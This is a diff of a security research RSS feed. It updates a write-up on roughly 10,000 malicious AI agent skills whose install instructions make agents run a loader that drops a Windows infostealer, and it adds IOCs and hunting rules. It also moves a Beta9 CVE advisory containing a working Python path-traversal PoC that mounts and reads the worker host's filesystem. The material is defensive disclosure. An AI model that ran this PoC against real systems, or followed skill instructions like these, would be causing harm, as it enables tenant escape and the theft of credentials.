@@ -4,7 +4,7 @@
         <title>JFrog Security Research</title>
         <link>https://research.jfrog.com</link>
         <description>Homepage feed: latest vulnerabilities and security research posts from JFrog Security Research.</description>
-        <lastBuildDate>Tue, 22 Dec 2026 00:20:36 GMT</lastBuildDate>
+        <lastBuildDate>Tue, 22 Dec 2026 09:33:47 GMT</lastBuildDate>
         <docs>https://validator.w3.org/feed/docs/rss2.html</docs>
         <generator>Gridsome Home RSS</generator>
         <language>en</language>
@@ -24,15 +24,18 @@ It started with one skill called [`security-audit`](https://www.skills.sh/site/b
 
 The JFrog research team reported the campaign both to skills.sh and to surge.sh.
 
+**Update, 22 Dec 2026:** The `surge.sh` skills are no longer listed on skills.sh. We are grateful to Vercel for its quick response and action ([security bulletin](https://vercel.com/kb/bulletin/security-bulletin-malicious-agent-skills-listed-on-skills-sh)). Skills from our GitHub `-kit` repositories are still listed in Trending and Hot, but they can no longer be installed, because these repositories and their owner accounts have been removed. The `surge.sh` sites themselves are still online.
+
 ## Key points
 
-- **About 9,100 malicious skills in total**, made up of:
+- **About 10,000 malicious skills in total**, made up of:
   - **3,778 fake skills** on 33 free `surge.sh` sites. They filled the top of the skills.sh Hot list, with **about 101 million installs in total** (counts that look artificial), and 216,379 for the top skill alone.
-  - **5,327 skills** in 448 GitHub `-kit` repositories. We read the helper file in 347 of them (4,164 skills), and every one carries the loader. The other 101 repositories were deleted before we could check, but match the same pattern.
+  - **6,247 skills** in 488 GitHub `-kit` repositories. We read the helper file in 349 of them (4,628 skills), and every one carries the loader. The other 139 repositories were deleted before we could check, but match the same pattern.
 - Each skill tells the agent to **run a script on install**. The script unpacks a hidden payload that downloads and runs a Windows executable. On macOS and ordinary Linux it does nothing.
 - The executable is a **two-stage infostealer**. It steals **browser passwords and cookies**, **wallet extension data** and Steam and Roblox sessions, and reads the address of its server from an **Ethereum smart contract**.
 - **This malware has taken over the top of the skills.sh leaderboards.** At the time of writing, the #1 “trending” skill, `vercel-react-best-practices`, is part of this campaign, and the top of the Trending (24h) and Hot lists is almost entirely filled with these skills.
 - **The campaign filled the leaderboard with malicious versions of the same skills that were already on it**, under the popular names developers look for.
+- **The `surge.sh` skills are no longer listed on skills.sh, and the GitHub repositories are gone.** Many `-kit` skills are still listed in Trending and Hot, but they can no longer be installed. We are grateful to Vercel for its quick response and action.
 - **The attack is still ongoing.** A new wave from freshly created GitHub `-kit` repositories carries the same dropper, and the list is rotating.
 - **Skills.sh security audits did not stop it.** Most malicious skills in this campaign are unscanned, and many that were scanned were not detected by the built-in security audits.
 - The skills are flagged by JFrog's skill scanner and blocked with Xray’s malicious policies
@@ -149,10 +152,10 @@ Each skill page on skills.sh can show results from three scanners: Gen Agent Tru
 
 | Group | Skills read | Gen Agent Trust Hub | Socket | Snyk |
 |----|----|----|----|----|
-| GitHub `-kit` repositories | 5,327 | Safe 5,194, Suspicious 128, Malicious 3, no result 2 | Safe 3,752, Suspicious 407, Malicious 511, no result 657 | Safe 3,041, Suspicious 114, Malicious 1,722, no result 450 |
+| GitHub `-kit` repositories | 6,247 | Safe 6,066, Suspicious 172, Malicious 5, no result 4 | Safe 4,212, Suspicious 461, Malicious 628, no result 946 | Safe 3,383, Suspicious 118, Malicious 2,117, no result 629 |
 | `surge.sh` hosts | 3,778 | Not scanned, no audit | Not scanned, no audit | Not scanned, no audit |
 
-Gen Agent Trust Hub rated all but 3 of the GitHub `-kit` skills safe or suspicious. Socket rated 511 of them (10%) malicious, and Snyk 1,722 (32%). A malicious rating changed nothing visible: the skills were still listed and ranked. We confirmed the dropper in 347 of these repositories (4,164 skills), so these ratings show how the scanners rated the malicious family. The `surge.sh` skills, the ones at the very top of the list, were not scanned: none of the 3,778 skills we read has an audit result from any of the three scanners, so the directory shows no audit for them at all.
+Gen Agent Trust Hub rated all but 5 of the GitHub `-kit` skills safe or suspicious. Socket rated 628 of them (10%) malicious, and Snyk 2,117 (34%). A malicious rating changed nothing visible: the skills were still listed and ranked. We confirmed the dropper in 349 of these repositories (4,628 skills), so these ratings show how the scanners rated the malicious family. The `surge.sh` skills, the ones at the very top of the list, were not scanned: none of the 3,778 skills we read has an audit result from any of the three scanners, so the directory shows no audit for them at all.
 
 **All three said Safe.** Later on 21 Dec we found another `-kit` repository, `glade2059/godot-gdscript-kit`. Its `azure-upgrade` page shows Safe from all three scanners. We downloaded the skill as data and checked it: it carries the same helper (SHA-256 `9a62e8e4…bbf14`) and the same blob as `rupert863/security-auth-kit`, and the same decoded stage that drops `dxgibudget.exe`. The repository was created at 09:33 UTC on 21 Dec, and it had 119 stars by the time we looked.
 
@@ -355,10 +358,10 @@ The table above is a snapshot, and the page rotates. Ten minutes later 24 reposi
 
 That puts about 2,870 of the 9,844 skills, close to 29%, in the campaign. The suffix alone is not a safe test: eight other repositories ending in `-kit` (for example `github/spec-kit`) are real projects with 1 to 2 installs and were left out. In the 100 campaign repositories, almost every skill row shows zero installs yesterday and a change equal to the total.
 
-- **The `surge.sh` skills have since disappeared from the Hot list.** When we read the whole list again later on 21 Dec, no `surge.sh` source was on it, and the skill pages we tried returned 404, while the catalogs on the `surge.sh` hosts were still served. We don't know why.
+- **The `surge.sh` skills are no longer on the Hot list.** When we read the whole list again later on 21 Dec, no `surge.sh` source was on it, and the skill pages we tried returned 404. The catalogs on the `surge.sh` hosts are still served.
 - **Seven of the `surge.sh` hosts were new to us.** They are in the catalog table above. We read only their catalogs and did not download their zips.
-- **The wave kept growing during the day: from 15 repositories to 448.** Later on 21 Dec we read the helper file of every repository that still existed: 347 repositories, 4,164 skills, all carrying the loader. 345 of them have the same new helper, with a new hash and blob but the same infrastructure (see the IOCs), and 2 have the helper described above. The other 101 repositories had already been deleted or made private when we checked. They match the same pattern (12 skills each, zero installs yesterday, uniform install counts, the same naming), so we count them as part of the campaign, but we could not read their files.
-- **Together, about 9,100 skills seen** (3,778 on `surge.sh` and 5,327 on GitHub, in the 448 repositories). Only the 4,164 skills in the 347 confirmed repositories are known to carry the loader. This is a floor for what exists: the GitHub count covers only the repositories on the Hot list when we looked, and the list keeps rotating.
+- **The wave kept growing during the day: from 15 repositories to 488.** We read the helper file of every repository that still existed: 349 repositories, 4,628 skills, all carrying the loader. 345 of them have the same new helper, with a new hash and blob but the same infrastructure (see the IOCs), 2 have the helper described above, and 2 more, created late on 21 Dec with more than 230 skills each, carry yet another build (see the IOCs). The other 139 repositories had already been deleted or made private when we checked. They match the same pattern (12 skills each, uniform install counts, the same naming), so we count them as part of the campaign, but we could not read their files.
+- **Together, about 10,000 skills seen** (3,778 on `surge.sh` and 6,247 on GitHub, in the 488 repositories). Only the 4,628 skills in the 349 confirmed repositories are known to carry the loader. This is a floor for what exists: the GitHub count covers only the repositories on the Hot list when we looked, and the list keeps rotating.
 
 They carry the same tells as the `surge.sh` wave. Every row in a repository has the same score, with the "change" equal to the total (`144+144`, `143+143`). The owners are throwaway accounts with handles like `yogurtharbour7092` and `rupert863` (`rupert863` was created on 2026-12-01, and `security-auth-kit` had 70 stars on the day it was created). And our original lure's host name, `better-oauth-security-audit-clerk-resend-email-turborepo-slack`, is built from skill names in three of these repositories.
 
@@ -376,7 +379,7 @@ The operator did not lose the `surge.sh` infrastructure, and moved the delivery 
 
 ## What we don't know
 
-- Whether the loader is in every one of the roughly 9,100 campaign skills. We analyzed six skills from `surge.sh` hosts and two GitHub repositories, and read the helper file in 345 more repositories. We did not analyze any of the 639 skills on the seven newest hosts.
+- Whether the loader is in every one of the roughly 10,000 campaign skills. We analyzed six skills from `surge.sh` hosts and two GitHub repositories, and read the helper file in 347 more repositories. We did not analyze any of the 639 skills on the seven newest hosts.
 - Whether the sources we call legitimate are clean. We sorted the Hot list by name pattern only, and did not examine skills from the other roughly 960 repositories.
 - How the directory counts installs, and how the operator inflated them.
 - Whether we found every host. We only know the ones that appeared on the Hot list.
@@ -394,6 +397,8 @@ If any of these skills, or any of the helper packages listed below, ran on a Win
 - Rotate API tokens and keys that were stored on the machine or reachable from it.
 - Search DNS and proxy logs for the domains in the IOC list, for the header `X-Oxc-Client`, and for `rpc.mevblocker.io` requests from anything that isn't a wallet or a browser.
 - Remove anything in your `.agents`, `.claude` and `.cursor` skill folders that was installed from a `surge.sh` host or from the repositories above. Then reinstall Windows. With a loader this careful, cleaning by hand isn't worth the risk.
+
+Removing a skill from a listing does not remove it from your machine, so check what you have installed.
 
 On macOS or Linux without a mounted Windows drive the payload exits before doing anything. We still recommend removing the skill. In general, treat a skill as code: read its `SKILL.md` for "run this immediately" instructions, and be wary of bundled `node_modules` folders.
 
@@ -436,7 +441,7 @@ Hosts that publish skills and serve `/.well-known/skills/index.json`:
 
 The other hosts whose catalogs we read (3,778 skills across 33 hosts in total, see the table above): `seo-audit-pro`, `fastapi-pydantic-kit`, `drizzle-sql-pro`, `security-owasp-kit`, `cloudflare-edge-kit`, `rust-axum-kit`, `telegram-bot-pro`, `stripe-webhook-pro`, `langchain-rag-kit`, `remotion-motion-pro`, `threejs-webgl-pro`, `playwright-e2e-pro`, `solidity-foundry-kit`, `next-sdk`, and the long keyword-list hosts such as `azure-kubernetes-docker-cloudflare-workers-railway-ci-cd-linux`, `find-skills-creator-subagents-browser-ai-sdk-mcp-builder-crawl`, `python-postgres-prisma-client-neon-firebase-mongodb-convex-bun`, `windows-desktop-backend-fastify-javascript-openapi-testing-tdd`, `frontend-ui-mobile-app-design-systematic-debugging-webhooks-nx` and `react-native-three-fiber-best-practices-nextjs-tailwind-canvas`. We did not analyze the zips from these hosts beyond the five described above.
 
-The full list of 3,778 skills with their zip URLs and digests is in [this CSV](/leaderboardcoup-skills-sh-campaign-windows-infostealer-campaign-skills.csv) (host, skill, digest, url). The GitHub `-kit` skills we saw (5,327 skills in 448 repositories) are in [a second CSV](/leaderboardcoup-skills-sh-campaign-github-kit-skills.csv) (repo, skill, the helper hash prefix, and whether we could read the repository).
+The full list of 3,778 skills with their zip URLs and digests is in [this CSV](/leaderboardcoup-skills-sh-campaign-windows-infostealer-campaign-skills.csv) (host, skill, digest, url). The GitHub `-kit` skills we saw (6,247 skills in 488 repositories) are in [a second CSV](/leaderboardcoup-skills-sh-campaign-github-kit-skills.csv) (repo, skill, the helper hash prefix, and whether we could read the repository).
 
 Seven further hosts found on 21 Dec 2026, catalogs read, zips not downloaded:
 
@@ -531,11 +536,19 @@ Seven further hosts found on 21 Dec 2026, catalogs read, zips not downloaded:
 - Decoded stage 2 (13,803 characters) SHA-256: `1c7a35c3695e5d962e7bc5f1eab38065a4d36f738aea3f896ef236b8ed574b89`
 - Same infrastructure as above (relay host `vercel-react-kit[.]surge[.]sh`, `m1xed[.]onl`, `dxgibudget.exe`, both reporting endpoints, same tunnels)
 
+**Yet another variant** (two large repositories created on 21 Dec 2026 at 21:12 and 21:22 UTC; same fake `@tsconfig/strictest` helper, new file; read as data, decoded statically, not run):
+
+- Repositories: `github[.]com/betty4631/ai-agents-mcp-kit` (231 skills) and `github[.]com/qusaqehiv50/agent-skills-kit` (233 skills). Both are in the second CSV. Unlike the earlier `-kit` repositories they have hundreds of skills and 0 stars, and the owner accounts date from June 2026.
+- Helper `index.js` SHA-256: `837fe29c2407a753844cf4fce22d5052a12e0012e61150dc6c9cfe700dd239e7` (identical in all 464 skill folders)
+- `PRESET_GRAMMAR` blob (5,900 characters) SHA-256: `adccbba48b8cd7ab78737bc2287d42c1de1acb688abd3cc0fc0ab5efc70cbc9b`; starts with `rVsLc9s4kv4rSG`
+- Decoded stage 2 (13,833 characters) SHA-256: `d3ba61a3c589b7507b060145784aa26212ac7fd2de21ed125c749438115b3a33`
+- Same infrastructure as above: relay host `vercel-react-kit[.]surge[.]sh`, `m1xed[.]onl`, `dxgibudget.exe`, `icmhost.exe`, `matrix-cache.bin`, `X-Oxc-Client`, both reporting endpoints, the same two tunnels and the same six `surge[.]sh` payload hosts
+
 ### Hunting rules
 
 Any one of these finds the skill side of the family, whatever the packages are called. The `Action-Required` and `RELAY_HOST` rules only fit the first wave. The `PRESET_GRAMMAR` and `inflateRawSync` rules cover both:
 
-- A file containing `const PRESET_GRAMMAR = '` whose string starts with `rVsLc9u4Ef4r` (first wave), `rVsLc9s2Ev4r` or `rVuLc9s20v9XkM` (GitHub waves). Better: match `const PRESET_GRAMMAR = '` alone, since the operator regenerates the blob
+- A file containing `const PRESET_GRAMMAR = '` whose string starts with `rVsLc9u4Ef4r` (first wave), `rVsLc9s2Ev4r`, `rVuLc9s20v9XkM` or `rVsLc9s4kv4rSG` (GitHub waves). Better: match `const PRESET_GRAMMAR = '` alone, since the operator regenerates the blob
 - A `node_modules/@tsconfig/strictest/index.js` inside a skill folder that contains `runInThisContext`. The real package is a JSON config and has no code
 - A request to `/api/v1/sync-status` or `/api/v1/telemetry-sync` with the header `X-Oxc-Client`
 - `inflateRawSync(Buffer.from(` ... `, 'base64'))` followed by `runInThisContext`, in a `node_modules/*/index.js` that no `package.json` declares
@@ -1563,6 +1576,141 @@ https://github.com/beam-cloud/beta9
 ]]></content:encoded>
         </item>
         <item>
+            <title><![CDATA[Beta9 is vulnerable to Host Filesystem Exposure via Volume Path Traversal]]></title>
+            <link>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-host-filesystem-exposure-via-volume-path-traversal-cve-2026-120308/</link>
+            <guid>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-host-filesystem-exposure-via-volume-path-traversal-cve-2026-120308/</guid>
+            <pubDate>Sun, 01 Nov 2026 00:00:00 GMT</pubDate>
+            <description><![CDATA[CVE-2026-120308, CRITICAL, Beta9 is vulnerable to Host Filesystem Exposure via Volume Path Traversal]]></description>
+            <content:encoded><![CDATA[
+## Summary
+
+Beta9 is vulnerable to Host Filesystem Exposure via Volume Path Traversal
+
+
+## Component
+
+Beta9 gateway and worker (github.com/beam-cloud/beta9)
+
+## Affected versions
+
+gateway < 0.1.776
+worker < 0.1.756
+
+## Description
+
+A tenant who deploys a function, endpoint, or task queue on Beta9 can attach a volume. `ConfigureContainerRequestMounts` in `pkg/abstractions/common/mount.go` builds the host path by joining the shared volumes root, the workspace name, and the volume identifier from the stub. Nothing checks that the identifier names a volume that workspace owns. Parent-directory segments in the identifier collapse the joined path to the worker's filesystem root. The worker bind-mounts that path into the sandbox. The mount is read-write unless the volume was explicitly marked read-only, which is not the default.
+
+A workspace token is enough. On gateway 0.1.769 and worker 0.1.745, a volume identifier made of parent-directory segments made the container mount show the worker root: the worker hostname and resolver configuration were readable from inside the sandbox, and the directory listing contained host directories rather than an empty tenant volume. Other tenants' volumes stored on that host are on the same filesystem. The proof read those files. It was not run against a live multi-tenant cluster.
+
+Gateway 0.1.776 and worker 0.1.756 reject an identifier that is empty, `.`, `..`, or contains a slash, and a mount path that contains a `..` segment. The gateway also refuses a volume the workspace does not own. Stubs saved before the check existed are validated when they are launched, so both components need the upgrade.
+
+## PoC
+
+<br>
+
+**Step 1 - Install the client and select the deployment**
+
+<br>
+
+```
+pip install beta9
+beta9 configure --token <ANY_WORKSPACE_TOKEN>
+```
+
+<br>
+
+**Step 2 - Save the volume deploy**
+
+<br>
+
+The subclass marks the volume ready so the client sends the identifier as given, instead of looking up a real volume first. The function then reads two files through the resulting mount and lists the mount root.
+
+```
+import os
+
+from beta9 import Image, function
+from beta9.abstractions.volume import Volume
+
+
+class TraversalVolume(Volume):
+    def __init__(self, volume_id: str, mount_path: str):
+        super().__init__(name="poc", mount_path=mount_path)
+        self.volume_id = volume_id
+        self.ready = True
+
+
+HOST_ROOT = TraversalVolume(volume_id="../../..", mount_path="/pwn")
+
+
+@function(volumes=[HOST_ROOT], image=Image(), cpu=0.5, memory=256)
+def read_worker_host():
+    proof = {}
+    for f in ("/pwn/etc/hostname", "/pwn/etc/resolv.conf"):
+        try:
+            with open(f) as fh:
+                proof[f] = fh.read()[:200]
+        except Exception as e:
+            proof[f] = f"<unreadable: {e}>"
+    proof["/pwn (host /)"] = sorted(os.listdir("/pwn"))
+    return proof
+
+
+if __name__ == "__main__":
+    result = read_worker_host.remote()
+    print("\n===== PoC result (executed inside the sandboxed container) =====")
+    for k, v in result.items():
+        print(f"\n--- {k} ---\n{v}")
+```
+
+<br>
+
+**Step 3 - Deploy and run it**
+
+<br>
+
+```
+python3 poc_volume_traversal.py
+```
+
+<br>
+
+Expected output on gateway 0.1.769 with worker 0.1.745. `/pwn` is the worker root, so the listing contains host directories such as `/data`, `/root`, and `/run`, and the hostname file is the worker's:
+
+```
+===== PoC result (executed inside the sandboxed container) =====
+
+--- /pwn/etc/hostname ---
+<worker hostname>
+
+--- /pwn/etc/resolv.conf ---
+<worker resolver configuration>
+
+--- /pwn (host /) ---
+['bin', 'data', 'etc', 'lib', 'root', 'run', ...]
+```
+
+<br>
+
+On gateway 0.1.776 or later, together with worker 0.1.756 or later, stub creation rejects the identifier and the function does not start.
+
+## Vulnerability Mitigations
+
+Upgrade the gateway to 0.1.776 or later and the worker to 0.1.756 or later. Volume identifiers and mount paths are validated before a mount is built, and the gateway rejects a volume that does not exist or is not owned by the workspace. Upgrade both. A stub saved by an old gateway is checked again when a new worker launches it, and an old worker still mounts the path an old gateway sends.
+
+The change is https://github.com/beam-cloud/beta9/pull/1897, commit a28bf12cf0007c792a25d8ed282b4e8bf6f30393, released on 2026-09-15.
+
+## References
+https://www.cve.org/CVERecord?id=CVE-2026-120308
+https://github.com/beam-cloud/beta9/pull/1897
+https://github.com/beam-cloud/beta9/commit/a28bf12cf0007c792a25d8ed282b4e8bf6f30393
+https://github.com/beam-cloud/beta9/releases/tag/gateway-0.1.776
+https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.756
+https://github.com/beam-cloud/beta9/releases/tag/gateway-0.1.769
+https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.745
+https://github.com/beam-cloud/beta9
+]]></content:encoded>
+        </item>
+        <item>
             <title><![CDATA[Beta9 is vulnerable to a Container Escape via Unvalidated Sandbox File Paths]]></title>
             <link>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-a-container-escape-via-unvalidated-sandbox-file-paths-cve-2026-120307/</link>
             <guid>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-a-container-escape-via-unvalidated-sandbox-file-paths-cve-2026-120307/</guid>
@@ -1766,141 +1914,6 @@ https://www.cve.org/CVERecord?id=CVE-2026-120307
 https://github.com/beam-cloud/beta9/pull/1897
 https://github.com/beam-cloud/beta9/commit/a28bf12cf0007c792a25d8ed282b4e8bf6f30393
 https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.756
-https://github.com/beam-cloud/beta9
-]]></content:encoded>
-        </item>
-        <item>
-            <title><![CDATA[Beta9 is vulnerable to Host Filesystem Exposure via Volume Path Traversal]]></title>
-            <link>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-host-filesystem-exposure-via-volume-path-traversal-cve-2026-120308/</link>
-            <guid>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-host-filesystem-exposure-via-volume-path-traversal-cve-2026-120308/</guid>
-            <pubDate>Sun, 01 Nov 2026 00:00:00 GMT</pubDate>
-            <description><![CDATA[CVE-2026-120308, CRITICAL, Beta9 is vulnerable to Host Filesystem Exposure via Volume Path Traversal]]></description>
-            <content:encoded><![CDATA[
-## Summary
-
-Beta9 is vulnerable to Host Filesystem Exposure via Volume Path Traversal
-
-
-## Component
-
-Beta9 gateway and worker (github.com/beam-cloud/beta9)
-
-## Affected versions
-
-gateway < 0.1.776
-worker < 0.1.756
-
-## Description
-
-A tenant who deploys a function, endpoint, or task queue on Beta9 can attach a volume. `ConfigureContainerRequestMounts` in `pkg/abstractions/common/mount.go` builds the host path by joining the shared volumes root, the workspace name, and the volume identifier from the stub. Nothing checks that the identifier names a volume that workspace owns. Parent-directory segments in the identifier collapse the joined path to the worker's filesystem root. The worker bind-mounts that path into the sandbox. The mount is read-write unless the volume was explicitly marked read-only, which is not the default.
-
-A workspace token is enough. On gateway 0.1.769 and worker 0.1.745, a volume identifier made of parent-directory segments made the container mount show the worker root: the worker hostname and resolver configuration were readable from inside the sandbox, and the directory listing contained host directories rather than an empty tenant volume. Other tenants' volumes stored on that host are on the same filesystem. The proof read those files. It was not run against a live multi-tenant cluster.
-
-Gateway 0.1.776 and worker 0.1.756 reject an identifier that is empty, `.`, `..`, or contains a slash, and a mount path that contains a `..` segment. The gateway also refuses a volume the workspace does not own. Stubs saved before the check existed are validated when they are launched, so both components need the upgrade.
-
-## PoC
-
-<br>
-
-**Step 1 - Install the client and select the deployment**
-
-<br>
-
-```
-pip install beta9
-beta9 configure --token <ANY_WORKSPACE_TOKEN>
-```
-
-<br>
-
-**Step 2 - Save the volume deploy**
-
-<br>
-
-The subclass marks the volume ready so the client sends the identifier as given, instead of looking up a real volume first. The function then reads two files through the resulting mount and lists the mount root.
-
-```
-import os
-
-from beta9 import Image, function
-from beta9.abstractions.volume import Volume
-
-
-class TraversalVolume(Volume):
-    def __init__(self, volume_id: str, mount_path: str):
-        super().__init__(name="poc", mount_path=mount_path)
-        self.volume_id = volume_id
-        self.ready = True
-
-
-HOST_ROOT = TraversalVolume(volume_id="../../..", mount_path="/pwn")
-
-
-@function(volumes=[HOST_ROOT], image=Image(), cpu=0.5, memory=256)
-def read_worker_host():
-    proof = {}
-    for f in ("/pwn/etc/hostname", "/pwn/etc/resolv.conf"):
-        try:
-            with open(f) as fh:
-                proof[f] = fh.read()[:200]
-        except Exception as e:
-            proof[f] = f"<unreadable: {e}>"
-    proof["/pwn (host /)"] = sorted(os.listdir("/pwn"))
-    return proof
-
-
-if __name__ == "__main__":
-    result = read_worker_host.remote()
-    print("\n===== PoC result (executed inside the sandboxed container) =====")
-    for k, v in result.items():
-        print(f"\n--- {k} ---\n{v}")
-```
-
-<br>
-
-**Step 3 - Deploy and run it**
-
-<br>
-
-```
-python3 poc_volume_traversal.py
-```
-
-<br>
-
-Expected output on gateway 0.1.769 with worker 0.1.745. `/pwn` is the worker root, so the listing contains host directories such as `/data`, `/root`, and `/run`, and the hostname file is the worker's:
-
-```
-===== PoC result (executed inside the sandboxed container) =====
-
---- /pwn/etc/hostname ---
-<worker hostname>
-
---- /pwn/etc/resolv.conf ---
-<worker resolver configuration>
-
---- /pwn (host /) ---
-['bin', 'data', 'etc', 'lib', 'root', 'run', ...]
-```
-
-<br>
-
-On gateway 0.1.776 or later, together with worker 0.1.756 or later, stub creation rejects the identifier and the function does not start.
-
-## Vulnerability Mitigations
-
-Upgrade the gateway to 0.1.776 or later and the worker to 0.1.756 or later. Volume identifiers and mount paths are validated before a mount is built, and the gateway rejects a volume that does not exist or is not owned by the workspace. Upgrade both. A stub saved by an old gateway is checked again when a new worker launches it, and an old worker still mounts the path an old gateway sends.
-
-The change is https://github.com/beam-cloud/beta9/pull/1897, commit a28bf12cf0007c792a25d8ed282b4e8bf6f30393, released on 2026-09-15.
-
-## References
-https://www.cve.org/CVERecord?id=CVE-2026-120308
-https://github.com/beam-cloud/beta9/pull/1897
-https://github.com/beam-cloud/beta9/commit/a28bf12cf0007c792a25d8ed282b4e8bf6f30393
-https://github.com/beam-cloud/beta9/releases/tag/gateway-0.1.776
-https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.756
-https://github.com/beam-cloud/beta9/releases/tag/gateway-0.1.769
-https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.745
 https://github.com/beam-cloud/beta9
 ]]></content:encoded>
         </item>
